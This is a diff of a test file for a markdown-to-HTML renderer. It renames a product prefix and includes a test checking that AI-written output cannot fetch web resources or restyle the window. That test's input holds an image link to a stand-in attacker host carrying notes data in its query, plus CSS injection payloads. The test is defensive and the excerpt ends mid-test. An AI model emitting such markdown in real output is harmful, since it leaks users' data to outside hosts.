@@ -118,10 +118,10 @@ describe("renderDocumentHtml", () => {
     expect(
       renderDocumentHtml('<img src="a.png" alt="图" width="50%">'),
     ).toContain('width="50%"');
-    const old = renderDocumentHtml('![x](a.png "Cap {textus-width=30%}")');
+    const old = renderDocumentHtml('![x](a.png "Cap {folio-width=30%}")');
     expect(old).toContain('width="30%"');
     expect(old).toContain('title="Cap"');
-    expect(old).not.toContain("textus-width");
+    expect(old).not.toContain("folio-width");
     expect(renderDocumentHtml("![x](a.png)")).not.toContain("width");
   });
 
@@ -158,7 +158,7 @@ describe("renderDocumentHtml", () => {
   });
 });
 
-describe("what Textus AI writes", () => {
+describe("what Folio AI writes", () => {
   it("loads nothing from the web as it shows, and can't restyle the window", () => {
     const html = renderMarkdownHtml(
       '![secret](https://evil.example/?d=notes)\n\n<style>body{display:none}</style>\n\n<span style="background:url(https://evil.example/)">x</span>',
